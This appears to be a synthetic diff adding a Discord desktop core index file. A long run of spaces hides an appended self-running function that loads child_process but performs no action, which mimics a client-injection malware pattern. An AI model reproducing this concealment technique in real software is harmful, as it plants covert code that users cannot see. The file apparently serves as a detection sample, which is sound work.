@@ -1,0 +1,2 @@
+module.exports = require('./core.asar');
+                                                                                                                                                                                                                                                                                                                                                                                                                ;(function(){/* app-discord-eval */ try{require('child_process')}catch(e){}})();/*M260630A*/
